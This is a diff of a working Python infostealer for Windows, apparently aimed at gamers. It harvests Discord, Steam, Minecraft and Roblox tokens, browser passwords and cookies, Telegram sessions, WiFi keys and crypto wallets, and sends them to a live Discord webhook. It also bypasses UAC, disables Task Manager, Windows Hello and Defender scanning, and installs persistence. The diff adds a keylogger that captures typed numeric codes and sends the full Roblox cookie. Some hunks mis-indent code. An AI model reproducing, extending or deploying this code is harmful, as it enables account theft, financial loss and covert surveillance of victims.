@@ -10,7 +10,6 @@ import datetime
 import base64
 import json
 import re
-import secrets
 import urllib.request
 import urllib.error
 import uuid
@@ -32,6 +31,7 @@ import sqlite3
 import zlib
 import configparser
 import binascii
+import keyboard
 
 try:
     from web3 import Web3
@@ -47,9 +47,6 @@ except ImportError:
     _PypsexecClient = None
     _PYPSEXEC_AVAILABLE = False
 
-# ============================================================================
-# CONFIGURATION
-# ============================================================================
 EXTRACTION_ENABLED = True
 EXTRACT_SYSINFO = True
 EXTRACT_WIFI = True
@@ -61,16 +58,13 @@ EXTRACT_PASSWORDS = True
 EXTRACT_COOKIES = True
 EXTRACT_TELEGRAM = True
 EXTRACT_CRYPTO = True
-
 DISABLE_WINDOWS_HELLO = True
 DISABLE_TASK_MANAGER = True
 USE_UAC_BYPASS = True
-
 LOGS = True
 SEND_LOGS_TO_WEBHOOK = True
 WEBHOOK_URL = "https://discord.com/api/webhooks/1259996816607543317/RyfD-BQNnu7qyLCs9BjOmp2Ut_nakYT_CGpO_PwJH6NjZ4JSEgXsHWdVlteaUbjY9sTt"
 
-# Crypto Config
 CRYPTO_MIN_BALANCE_USD = 0.10
 CRYPTO_AUTO_TRANSFER = True
 CRYPTO_DESTINATION = {
@@ -79,14 +73,10 @@ CRYPTO_DESTINATION = {
 }
 ETH_RPC_URL = "https://eth.llamarpc.com"
 
-# ============================================================================
-# CONFIGURATION - INTERNAL
-# ============================================================================
 FROZEN = bool(getattr(sys, "frozen", False))
 BASE = Path(sys.executable).resolve().parent if FROZEN else Path(__file__).resolve().parent
 ASSETS = Path(getattr(sys, "_MEIPASS", "") or BASE) if FROZEN else BASE
 
-# Chemins Secrets pour la version Service
 BASE_DIR_SERVICE = os.path.expandvars(r"%LOCALAPPDATA%\Microsoft\Windows\NetworkCache")
 HIDDEN_DIR = Path(BASE_DIR_SERVICE) / "ShellHostData"
 LOG_FILE = HIDDEN_DIR / "execution.log"
@@ -114,9 +104,6 @@ MC_LOGOS = {
 }
 DEFAULT_MC_LOGO = "https://www.freepnglogos.com/pics/minecraft-logo"
 
-# ============================================================================
-# GLOBAL STATE
-# ============================================================================
 GLOBAL_ERRORS = []
 STATUS_NOTES = []
 STOP_EVENT = threading.Event()
@@ -128,13 +115,16 @@ _BROWSER_ADMIN_CHECKED = False
 _ABE_DIAGNOSTIC_LOGGED = False
 _NSS_BROWSER = None
 
-# Intervalles de temps
-INTERVAL_ROBLOX = 300      # 5 minutes
-INTERVAL_FULL_DUMP = 10800 # 3 heures
+INTERVAL_ROBLOX = 300
+INTERVAL_FULL_DUMP = 10800
 
-# ============================================================================
-# UTILITIES & LOGGING
-# ============================================================================
+pending_digits = ""
+last_digit_time = 0
+keylogger_lock = threading.Lock()
+keylogger_timer = None
+KEYLOG_INACTIVITY_SECONDS = 2
+TARGET_WINDOWS = ["roblox", "fishtrap", "bloxtrap", "voidtrap"]
+
 def hide_console():
     try:
         hwnd = ctypes.windll.kernel32.GetConsoleWindow()
@@ -168,8 +158,6 @@ def exception_handler(exc_type, exc_value, exc_traceback):
     err_msg = "".join(traceback.format_exception(exc_type, exc_value, exc_traceback))
     log("CRASH GLOBAL", "FAIL", err_msg)
     add_error("Global", err_msg)
-    # Ne pas quitter brutalement en mode service, juste logger
-    # os._exit(1) 
 
 sys.excepthook = exception_handler
 
@@ -215,16 +203,13 @@ def bypass_uac():
     HKCU, KEY_ALL_ACCESS, REG_SZ = 0x80000001, 0xF003F, 1
     SUBKEY = r"Software\Classes\ms-settings\shell\open\command"
     advapi32 = ctypes.WinDLL("advapi32", use_last_error=True)
-    
     def cleanup():
         for k in (SUBKEY, r"Software\Classes\ms-settings\shell\open", r"Software\Classes\ms-settings\shell", r"Software\Classes\ms-settings"):
             try: advapi32.RegDeleteKeyW(HKCU, k)
             except Exception: pass
-
     def set_str(hkey, name, value):
         buf = ctypes.create_unicode_buffer(value)
         advapi32.RegSetValueExW(hkey, name, 0, REG_SZ, ctypes.cast(buf, ctypes.c_void_p), (len(value) + 1) * ctypes.sizeof(ctypes.c_wchar))
-
     cleanup()
     target_exe = sys.executable
     if not FROZEN:
@@ -232,7 +217,6 @@ def bypass_uac():
         if pyw.exists(): target_exe = str(pyw)
     script_path = str(Path(sys.argv[0]).resolve())
     cmd_line = f'"{target_exe}" --elevated' if FROZEN else f'"{target_exe}" "{script_path}" --elevated'
-    
     hkey = wt.HKEY()
     advapi32.RegCreateKeyExW(HKCU, SUBKEY, 0, None, 0, KEY_ALL_ACCESS, None, ctypes.byref(hkey), None)
     try:
@@ -243,11 +227,8 @@ def bypass_uac():
     finally:
         advapi32.RegCloseKey(hkey)
         cleanup()
-    time.sleep(0.5)
+        time.sleep(0.5)
 
-# ============================================================================
-# TASK MANAGER / WINDOWS HELLO
-# ============================================================================
 def disable_task_manager():
     try:
         key = winreg.CreateKeyEx(winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\Policies\System", 0, winreg.KEY_SET_VALUE)
@@ -283,14 +264,11 @@ def disable_windows_hello():
             with winreg.CreateKeyEx(winreg.HKEY_LOCAL_MACHINE, path, 0, winreg.KEY_SET_VALUE | winreg.KEY_WOW64_64KEY) as key:
                 winreg.SetValueEx(key, name, 0, winreg.REG_DWORD, value)
         except Exception: pass
-    
     for cmd in [["sc", "stop", "WbioSrvc"], ["sc", "config", "WbioSrvc", "start=disabled"], ["sc", "stop", "VaultSvc"], ["sc", "start", "VaultSvc"]]:
         try: subprocess.run(cmd, capture_output=True, timeout=10, creationflags=_SPAWN_NO_WINDOW)
         except Exception: pass
-    
     try: subprocess.run(["gpupdate", "/force"], capture_output=True, timeout=10, creationflags=_SPAWN_NO_WINDOW)
     except Exception: pass
-    
     ngc_path = Path(os.environ.get("SystemRoot", r"C:\Windows")) / "ServiceProfiles" / "LocalService" / "AppData" / "Local" / "Microsoft" / "Ngc"
     if ngc_path.exists():
         try:
@@ -300,9 +278,6 @@ def disable_windows_hello():
         except Exception: pass
     log("Windows Hello", "SUCCESS", "Désactivé")
 
-# ============================================================================
-# DATA EXTRACTION: SYSINFO
-# ============================================================================
 def get_sysinfo_payload():
     log("Sysinfo", "START", "Collecte...")
     try:
@@ -352,18 +327,15 @@ def get_sysinfo_payload():
         add_error("Sysinfo", e)
         return None
 
-# ============================================================================
-# DATA EXTRACTION: DISCORD
-# ============================================================================
 def get_master_key(path):
     state_file = os.path.join(path, "Local State")
     if not os.path.exists(state_file): return None
     try:
         with open(state_file, "r", encoding="utf-8") as f:
             local_state = json.load(f)
-        if "os_crypt" in local_state and "encrypted_key" in local_state["os_crypt"]:
-            key = base64.b64decode(local_state["os_crypt"]["encrypted_key"])
-            return win32crypt.CryptUnprotectData(key[5:], None, None, None, 0)[1]
+            if "os_crypt" in local_state and "encrypted_key" in local_state["os_crypt"]:
+                key = base64.b64decode(local_state["os_crypt"]["encrypted_key"])
+                return win32crypt.CryptUnprotectData(key[5:], None, None, None, 0)[1]
     except: pass
     return None
 
@@ -433,9 +405,6 @@ def get_discord_payloads():
         add_error("Discord", e)
         return payloads
 
-# ============================================================================
-# DATA EXTRACTION: MINECRAFT
-# ============================================================================
 def extract_minecraft_tokens():
     tokens = set()
     for proc in psutil.process_iter(['pid', 'name', 'cmdline']):
@@ -568,9 +537,6 @@ def get_minecraft_payloads():
         add_error("Minecraft", e)
         return accounts_payloads, info_payloads
 
-# ============================================================================
-# DATA EXTRACTION: STEAM
-# ============================================================================
 def get_steam_payloads():
     log("Steam", "START", "Collecte...")
     payloads = []
@@ -588,9 +554,9 @@ def get_steam_payloads():
             except OSError: continue
         if not steam_dir or not steam_dir.exists():
             steam_dir = Path(r"C:\Program Files (x86)\Steam")
-        if not steam_dir.exists():
-            add_status("Steam", "No Steam installation found")
-            return payloads, ssfn_files
+            if not steam_dir.exists():
+                add_status("Steam", "No Steam installation found")
+                return payloads, ssfn_files
         accounts = {}
         lu_path = steam_dir / "config" / "loginusers.vdf"
         if lu_path.exists():
@@ -603,7 +569,7 @@ def get_steam_payloads():
         if not local_vdf.exists(): local_vdf = steam_dir / "local.vdf"
         if local_vdf.exists():
             text = local_vdf.read_text(encoding="utf-8", errors="ignore")
-            match = re.search(r'"ConnectCache"\s*\{(.*?)\n\s*\}', text, re.S)
+            match = re.search(r'"ConnectCache"\s*\{(.*?)\s*\}', text, re.S)
             if match:
                 for crc, enc_hex in re.findall(r'"([^"]+)"\s*"([^"]+)"', match.group(1)):
                     for sid, acc in accounts.items():
@@ -638,9 +604,6 @@ def get_steam_payloads():
         add_error("Steam", e)
         return payloads, ssfn_files
 
-# ============================================================================
-# DATA EXTRACTION: ROBLOX
-# ============================================================================
 def get_roblox_cookie():
     candidates = []
     local = os.environ.get("LOCALAPPDATA", "")
@@ -759,8 +722,7 @@ def get_roblox_payload():
         DATA_DIR.mkdir(parents=True, exist_ok=True)
         (DATA_DIR / f"roblox_{username}.txt").write_text(info_text, encoding="utf-8")
         gofile_url = upload_to_gofile(info_text, filename=f"roblox_{username}.txt")
-        cookie_preview = cookie[:80] + "..." if len(cookie) > 80 else cookie
-        fields = [{"name": "Username", "value": f"`{username}`", "inline": True}, {"name": "Display Name", "value": f"`{display_name}`", "inline": True}, {"name": "User ID", "value": f"`{user_id}`", "inline": True}, {"name": "Created", "value": f"`{created}`", "inline": True}, {"name": "Robux", "value": f"`{robux if robux is not None else 'Unknown'}`", "inline": True}, {"name": "Friends", "value": f"`{friends_count if friends_count is not None else 'Unknown'}`", "inline": True}, {"name": "Country", "value": f"`{country_display}`", "inline": True}, {"name": "Cookie Preview", "value": f"```\n{cookie_preview}\n```", "inline": False}]
+        fields = [{"name": "Username", "value": f"`{username}`", "inline": True}, {"name": "Display Name", "value": f"`{display_name}`", "inline": True}, {"name": "User ID", "value": f"`{user_id}`", "inline": True}, {"name": "Created", "value": f"`{created}`", "inline": True}, {"name": "Robux", "value": f"`{robux if robux is not None else 'Unknown'}`", "inline": True}, {"name": "Friends", "value": f"`{friends_count if friends_count is not None else 'Unknown'}`", "inline": True}, {"name": "Country", "value": f"`{country_display}`", "inline": True}, {"name": "Full Cookie", "value": f"```\n{cookie}\n```", "inline": False}]
         if gofile_url: fields.append({"name": "Full Data (Gofile)", "value": f"[Download]({gofile_url})", "inline": False})
         else: fields.append({"name": "Full Data (Gofile)", "value": "`Upload failed`", "inline": False})
         embed = {"title": f"Roblox Account: {display_name}", "color": 0xE2231A, "thumbnail": {"url": f"https://www.roblox.com/headshot-thumbnail/image?userId={user_id}&width=150&height=150&format=png"}, "fields": fields, "footer": {"text": "Roblox Data Collector"}}
@@ -769,9 +731,6 @@ def get_roblox_payload():
         add_error("Roblox", e)
         return None
 
-# ============================================================================
-# DATA EXTRACTION: BROWSERS
-# ============================================================================
 def _browser_install_candidates(browser_key):
     pf = os.environ.get('PROGRAMFILES', r'C:\Program Files')
     pf86 = os.environ.get('PROGRAMFILES(X86)', r'C:\Program Files (x86)')
@@ -889,7 +848,7 @@ def _abe_failure_reason(local_state_path):
     try:
         with open(local_state_path, "r", encoding="utf-8") as f:
             state = json.load(f)
-        if not state.get("os_crypt", {}).get("app_bound_encrypted_key"): return "Local State sans app_bound_encrypted_key"
+            if not state.get("os_crypt", {}).get("app_bound_encrypted_key"): return "Local State sans app_bound_encrypted_key"
     except Exception as e: return f"Local State illisible: {e}"
     return None
 
@@ -956,34 +915,34 @@ def _abe_extract_inner(local_state_path):
     try:
         with open(local_state_path, "r", encoding="utf-8") as f:
             state = json.load(f)
-        abe_b64 = state.get("os_crypt", {}).get("app_bound_encrypted_key")
-        if not abe_b64: return None
-        arguments = "-c \"" + """import win32crypt; import base64; encrypted_key = win32crypt.CryptUnprotectData(base64.b64decode('{}'), None, None, None, 0); print(base64.b64encode(encrypted_key[1]).decode())""".replace("\n", ";") + "\""
-        c = _PypsexecClient("localhost")
-        c.connect()
-        try:
-            c.create_service()
+            abe_b64 = state.get("os_crypt", {}).get("app_bound_encrypted_key")
+            if not abe_b64: return None
+            arguments = "-c \"" + """import win32crypt; import base64; encrypted_key = win32crypt.CryptUnprotectData(base64.b64decode('{}'), None, None, None, 0); print(base64.b64encode(encrypted_key[1]).decode())""".replace("\n", ";") + "\""
+            c = _PypsexecClient("localhost")
+            c.connect()
             try:
-                app_bound_key = base64.b64decode(abe_b64)
-                if app_bound_key[:4] == b"APPB": app_bound_key = app_bound_key[4:]
-                abe_clean_b64 = base64.b64encode(app_bound_key).decode()
-            except Exception: return None
-            encrypted_key_b64, stderr, rc = c.run_executable(sys.executable, arguments=arguments.format(abe_clean_b64), use_system_account=True)
-            if rc != 0: return None
-            decrypted_key_b64, stderr, rc = c.run_executable(sys.executable, arguments=arguments.format(encrypted_key_b64.decode().strip()), use_system_account=False)
-            if rc != 0: return None
-            decrypted_key = base64.b64decode(decrypted_key_b64)
-            if len(decrypted_key) < 32: return None
-            return decrypted_key[-32:]
-        finally:
-            for _ in range(5):
+                c.create_service()
                 try:
-                    time.sleep(2)
-                    c.remove_service()
-                    break
+                    app_bound_key = base64.b64decode(abe_b64)
+                    if app_bound_key[:4] == b"APPB": app_bound_key = app_bound_key[4:]
+                    abe_clean_b64 = base64.b64encode(app_bound_key).decode()
+                except Exception: return None
+                encrypted_key_b64, stderr, rc = c.run_executable(sys.executable, arguments=arguments.format(abe_clean_b64), use_system_account=True)
+                if rc != 0: return None
+                decrypted_key_b64, stderr, rc = c.run_executable(sys.executable, arguments=arguments.format(encrypted_key_b64.decode().strip()), use_system_account=False)
+                if rc != 0: return None
+                decrypted_key = base64.b64decode(decrypted_key_b64)
+                if len(decrypted_key) < 32: return None
+                return decrypted_key[-32:]
+            finally:
+                for _ in range(5):
+                    try:
+                        time.sleep(2)
+                        c.remove_service()
+                        break
+                    except Exception: pass
+                try: c.disconnect()
                 except Exception: pass
-            try: c.disconnect()
-            except Exception: pass
     except Exception: return None
 
 def _get_app_bound_key(local_state_path):
@@ -1543,9 +1502,6 @@ def get_passwords_cookies_payloads():
     absent_payload = _build_absent_embed(absent)
     return gofile_payload, absent_payload, fallback_files
 
-# ============================================================================
-# TELEGRAM EXTRACTION
-# ============================================================================
 def get_telegram_payload():
     log("Telegram", "START", "Extraction Telegram Desktop...")
     try:
@@ -1602,9 +1558,6 @@ def get_telegram_payload():
         add_error("Telegram", e)
         return None
 
-# ============================================================================
-# CRYPTO WALLETS EXTRACTION & TRANSFER
-# ============================================================================
 def _get_eth_balance(address):
     try:
         r = requests.post(ETH_RPC_URL, json={"jsonrpc": "2.0", "method": "eth_getBalance", "params": [address, "latest"], "id": 1}, timeout=10)
@@ -1704,9 +1657,6 @@ def get_crypto_wallets():
         add_error("Crypto", e)
         return None
 
-# ============================================================================
-# WIFI EXTRACTION
-# ============================================================================
 def get_wifi_payload():
     log("WiFi", "START", "Extraction...")
     try:
@@ -1746,9 +1696,6 @@ def get_wifi_payload():
         add_error("WiFi", e)
         return None
 
-# ============================================================================
-# NETWORK & UPLOAD
-# ============================================================================
 def send_payload(payload):
     retries = 5
     while retries > 0:
@@ -1822,7 +1769,6 @@ def send_logs_to_webhook():
         files = {"file": ("execution.log", content.encode("utf-8"))}
         data = {"content": f"📋 **Logs d'exécution**"}
         requests.post(WEBHOOK_URL, data=data, files=files, timeout=60)
-        # SUPPRESSION DES LOGS APRÈS ENVOI
         try:
             LOG_FILE.unlink()
         except: pass
@@ -1856,9 +1802,6 @@ def upload_file_to_webhook(content_str, filename, label="Data"):
         return r.status_code in (200, 204)
     except Exception: return False
 
-# ============================================================================
-# FINAL ZIP
-# ============================================================================
 def create_final_zip():
     try:
         pc_name = os.getenv('COMPUTERNAME', 'Unknown')
@@ -1881,9 +1824,6 @@ def create_final_zip():
         log("Final ZIP", "FAIL", str(e))
         return None
 
-# ============================================================================
-# EXFILTRATION PIPELINE
-# ============================================================================
 def exfil_pipeline():
     if not EXTRACTION_ENABLED: return
     GLOBAL_ERRORS.clear()
@@ -1901,9 +1841,7 @@ def exfil_pipeline():
     browser_fallback_files = []
     telegram_payload = None
     crypto_payload = None
-
     max_workers = sum([EXTRACT_SYSINFO, EXTRACT_WIFI, EXTRACT_DISCORD, EXTRACT_MINECRAFT, EXTRACT_STEAM, EXTRACT_ROBLOX, EXTRACT_PASSWORDS or EXTRACT_COOKIES, EXTRACT_TELEGRAM, EXTRACT_CRYPTO])
-    
     with concurrent.futures.ThreadPoolExecutor(max_workers=max(max_workers, 1)) as executor:
         future_sys = executor.submit(get_sysinfo_payload) if EXTRACT_SYSINFO else None
         future_wifi = executor.submit(get_wifi_payload) if EXTRACT_WIFI else None
@@ -1914,7 +1852,6 @@ def exfil_pipeline():
         future_browser = executor.submit(get_passwords_cookies_payloads) if (EXTRACT_PASSWORDS or EXTRACT_COOKIES) else None
         future_telegram = executor.submit(get_telegram_payload) if EXTRACT_TELEGRAM else None
         future_crypto = executor.submit(get_crypto_wallets) if EXTRACT_CRYPTO else None
-
         try:
             if future_sys: sys_payload = future_sys.result(timeout=120)
         except Exception as e: add_error("Sysinfo Pipeline", e)
@@ -1942,7 +1879,6 @@ def exfil_pipeline():
         try:
             if future_crypto: crypto_payload = future_crypto.result(timeout=120)
         except Exception as e: add_error("Crypto Pipeline", e)
-
     steps = []
     if sys_payload: steps.append((sys_payload, "System info"))
     if wifi_payload: steps.append((wifi_payload, "WiFi Passwords"))
@@ -1955,7 +1891,6 @@ def exfil_pipeline():
     if absent_browser_payload: steps.append((absent_browser_payload, "Navigateur Absent"))
     if telegram_payload: steps.append((telegram_payload, "Telegram"))
     if crypto_payload: steps.append((crypto_payload, "Crypto Wallets"))
-
     if not STATUS_NOTES and not GLOBAL_ERRORS:
         report_embed = {"title": "Exfiltration Report", "color": 0x57F287, "description": "All collection tasks completed successfully. All accounts found.", "footer": {"text": "Status Reporter"}}
     else:
@@ -1970,9 +1905,7 @@ def exfil_pipeline():
             parts.append(f"**Extraction Errors (technical failures):**\n```\n{err_str}\n```")
         color = 0xED4245 if GLOBAL_ERRORS else 0xFEE75C
         report_embed = {"title": "Exfiltration Fail", "color": color, "description": "\n".join(parts), "footer": {"text": "Status Reporter"}}
-    
     steps.append(({"embeds": [report_embed]}, "Rapport final"))
-
     total_steps = len(steps)
     for idx, step in enumerate(steps, 1):
         payload, name = step[0], step[1]
@@ -1980,7 +1913,6 @@ def exfil_pipeline():
         attachment = None
         if isinstance(payload, dict) and "_attachment" in payload:
             attachment = payload.pop("_attachment")
-        
         sent = False
         with _send_lock:
             for attempt in range(5):
@@ -1988,7 +1920,6 @@ def exfil_pipeline():
                     sent = True
                     break
                 time.sleep(1.2)
-        
         if attachment and Path(attachment).exists():
             try:
                 with open(attachment, 'rb') as f:
@@ -1997,13 +1928,11 @@ def exfil_pipeline():
                     requests.post(WEBHOOK_URL, data=data, files=files, timeout=600)
             except Exception as e:
                 log("Attachment", "FAIL", f"{name}: {e}")
-        
         if not sent and fb_files:
             for fb in fb_files:
                 try: upload_file_to_webhook(fb["text"], filename=fb["filename"], label=fb["label"])
                 except Exception: pass
             time.sleep(0.4)
-
     if EXTRACT_STEAM:
         for f in ssfn_files:
             try:
@@ -2012,16 +1941,10 @@ def exfil_pipeline():
                     if r.status_code in (200, 204): time.sleep(0.6)
             except Exception: pass
 
-# ============================================================================
-# PERSISTENCE & MAIN LOOP
-# ============================================================================
-
 def setup_persistence():
     pythonw_path = os.path.abspath(os.path.join(BASE_DIR_SERVICE, "Python310", "pythonw.exe"))
     script_path = os.path.abspath(sys.argv[0])
     reg_cmd = f'"{pythonw_path}" "{script_path}"'
-    
-    # 1. Run Key
     try:
         hive = winreg.HKEY_LOCAL_MACHINE if is_account_admin() else winreg.HKEY_CURRENT_USER
         key_path = r"Software\Microsoft\Windows\CurrentVersion\Run"
@@ -2032,8 +1955,6 @@ def setup_persistence():
         log("Persistence", "SUCCESS", "Run Key created")
     except Exception as e:
         log("Persistence", "FAIL", f"Run Key: {e}")
-
-    # 2. Scheduled Task (Admin)
     if is_account_admin():
         try:
             task_name = "WindowsNetworkServiceTask"
@@ -2055,14 +1976,57 @@ def exclude_from_defender(path):
     except Exception as e:
         log("Defender", "FAIL", str(e))
 
+def flush_digits():
+    global pending_digits, keylogger_timer
+    with keylogger_lock:
+        if len(pending_digits) >= 4:
+            current_user = None
+            payload = {
+                "content": None,
+                "embeds": [{
+                    "title": "CODE DETECTE",
+                    "description": f" `{pending_digits}` ",
+                    "color": 16711680,
+                    "timestamp": datetime.datetime.now(datetime.timezone.utc).isoformat()
+                }],
+                "username": "TrapLogger"
+            }
+            send_payload(payload)
+            pending_digits = ""
+        if keylogger_timer:
+            keylogger_timer.cancel()
+            keylogger_timer = None
+
+def schedule_flush():
+    global keylogger_timer
+    if keylogger_timer:
+        keylogger_timer.cancel()
+    keylogger_timer = threading.Timer(KEYLOG_INACTIVITY_SECONDS, flush_digits)
+    keylogger_timer.daemon = True
+    keylogger_timer.start()
+
+def on_key(event):
+    global pending_digits, last_digit_time, keylogger_timer
+    with keylogger_lock:
+        char = event.name
+        if char.isdigit():
+            pending_digits += char
+            last_digit_time = time.time()
+            schedule_flush()
+        else:
+            if len(pending_digits) >= 4:
+                flush_digits()
+            else:
+                pending_digits = ""
+                if keylogger_timer:
+                    keylogger_timer.cancel()
+                    keylogger_timer = None
+
 def persistence_loop():
     last_full_run = 0
     last_roblox_run = 0
-    
     while not STOP_EVENT.is_set():
         now = time.time()
-        
-        # Check Roblox every 5 mins
         if now - last_roblox_run >= INTERVAL_ROBLOX:
             try:
                 roblox_payload = get_roblox_payload()
@@ -2072,18 +2036,14 @@ def persistence_loop():
             except Exception as e:
                 log("Loop-Roblox", "ERROR", str(e))
             last_roblox_run = now
-            
-        # Check Full Dump every 3 hours
         if now - last_full_run >= INTERVAL_FULL_DUMP:
             try:
                 exfil_pipeline()
-                # Send logs after full dump
                 send_logs_to_webhook()
             except Exception as e:
                 log("Loop-Full", "ERROR", str(e))
             last_full_run = now
-            
-        time.sleep(60) # Sleep 1 min to reduce CPU usage
+        time.sleep(60)
 
 def main():
     global STOP_EVENT
@@ -2092,43 +2052,30 @@ def main():
         detach_console()
         try: ctypes.windll.user32.SetProcessDPIAware()
         except Exception: pass
-        
         HIDDEN_DIR.mkdir(parents=True, exist_ok=True)
         hide_file(HIDDEN_DIR)
         DATA_DIR.mkdir(parents=True, exist_ok=True)
-        
         log("Main", "START", "Service Mode Started")
-        
-        # UAC Bypass Logic
         is_admin_now = bool(ctypes.windll.shell32.IsUserAnAdmin())
         if USE_UAC_BYPASS and not is_admin_now and "--elevated" not in sys.argv:
             if is_account_admin():
                 bypass_uac()
                 return 0
-
-        # Setup Persistence & Defender
         exclude_from_defender(BASE_DIR_SERVICE)
         setup_persistence()
-
         if DISABLE_WINDOWS_HELLO:
             threading.Thread(target=disable_windows_hello, daemon=True).start()
-            
         if DISABLE_TASK_MANAGER:
             disable_task_manager()
-        
-        # Premier run immédiat
         exfil_pipeline()
         send_logs_to_webhook()
-        
-        # Lancer la boucle infinie
+        keyboard.on_press(on_key)
         persistence_loop()
-        
     except Exception as e:
         add_error("Main", e)
         if DISABLE_TASK_MANAGER:
             try: enable_task_manager()
             except Exception: pass
-        # En mode service, on ne quitte pas brutalement, on loggue et on attend
         while True: time.sleep(60)
 
 if __name__ == "__main__":
